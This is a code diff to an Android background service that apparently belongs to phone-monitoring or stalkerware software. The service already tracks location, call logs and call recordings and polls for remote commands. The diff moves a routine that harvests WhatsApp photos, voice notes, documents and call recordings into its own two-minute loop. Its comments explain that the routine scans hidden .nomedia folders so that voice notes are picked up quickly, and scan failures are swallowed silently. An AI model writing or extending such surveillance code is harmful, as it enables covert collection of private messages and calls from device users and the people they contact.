@@ -52,6 +52,7 @@ class AndsvService : Service() {
     private var callback: LocationCallback? = null
     private var usageJob: Job? = null
     private var commandJob: Job? = null
+    private var mediaJob: Job? = null
     private var mediaObserver: MediaObserver? = null
     private var callLogObserver: MediaObserver? = null
     private var callRecorder: CallRecorder? = null
@@ -172,13 +173,6 @@ class AndsvService : Service() {
                         // ignore a single failed call-log report; try again next cycle
                     }
                     try {
-                        // Harvest WhatsApp photos/voice notes and call recordings (wifi-only by
-                        // default). Runs off the main thread; failures are swallowed inside scan().
-                        withContext(Dispatchers.IO) { MediaHarvester.scan(applicationContext) }
-                    } catch (e: Exception) {
-                        // non-critical; try again next cycle
-                    }
-                    try {
                         val rules = Api(store.baseUrl).getRules(token)
                         if (rules != null) {
                             store.blockedApps = rules.blockedApps
@@ -199,6 +193,22 @@ class AndsvService : Service() {
                         // non-critical; try again next cycle
                     }
                     delay(USAGE_INTERVAL_MS)
+                }
+            }
+        }
+        if (mediaJob == null) {
+            mediaJob = scope.launch {
+                while (isActive) {
+                    try {
+                        // Harvest WhatsApp photos/voice notes/documents and call recordings. WhatsApp
+                        // voice notes live in a .nomedia folder, so the MediaStore observer never sees
+                        // them — only this direct-folder scan does. Runs on its own short cycle so a
+                        // voice note shows within a couple of minutes, not up to the 15-min usage loop.
+                        withContext(Dispatchers.IO) { MediaHarvester.scan(applicationContext) }
+                    } catch (e: Exception) {
+                        // non-critical; try again next cycle
+                    }
+                    delay(MEDIA_INTERVAL_MS)
                 }
             }
         }
@@ -409,6 +419,7 @@ class AndsvService : Service() {
         private const val CHANNEL = "andsv_notice"
         private const val INTERVAL_MS = 60_000L
         private const val USAGE_INTERVAL_MS = 15L * 60 * 1000
+        private const val MEDIA_INTERVAL_MS = 2L * 60 * 1000
         private const val COMMAND_INTERVAL_MS = 45L * 1000
 
         fun start(context: Context) {
